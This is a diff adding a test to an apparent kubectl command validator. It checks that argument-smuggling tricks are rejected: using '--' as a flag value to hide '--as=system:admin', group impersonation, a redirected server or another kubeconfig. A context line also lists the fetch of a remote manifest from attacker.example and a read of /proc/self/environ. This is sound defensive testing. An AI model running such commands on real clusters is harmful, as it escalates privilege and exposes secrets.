@@ -39,6 +39,23 @@ test("submission rejects native connection overrides in runs, verifies and rollb
   }
 });
 
+test("a flag cannot take -- as its value to hide connection overrides after it", () => {
+  const cr = plan("kubectl get pods");
+  for (const run of [
+    "kubectl annotate ns default x=y --field-manager -- --as=system:admin --as-group=system:masters -s http://127.0.0.1:18082",
+    "kubectl scale deploy/web --replicas=2 --cache-dir -- --server=http://127.0.0.1:18082 --as=system:admin",
+    "kubectl scale deploy/web --replicas=2 -n -- --kubeconfig=/tmp/other",
+    "kubectl patch ns default -p -- --server=http://127.0.0.1:18082",
+  ]) {
+    cr.steps[0].run = run;
+    assert.throws(() => validateCommands(cr, ["kubectl"]), /value attached/, run);
+  }
+  for (const run of ["kubectl create job smoke --image=busybox -- curl -s http://web/healthz", "kubectl create job smoke --image=busybox -n prod -- curl -s http://web/healthz", "kubectl create job smoke --image=busybox -nprod -- curl -s http://web/healthz"]) {
+    cr.steps[0].run = run;
+    assert.doesNotThrow(() => validateCommands(cr, ["kubectl"]), run);
+  }
+});
+
 test("investigator refuses URL/file inputs, file templates and local output flags", () => {
   for (const text of [
     "get -f https://attacker.example/x.yaml", "get -f/tmp/plan.yaml", "get --filename=/proc/self/environ",
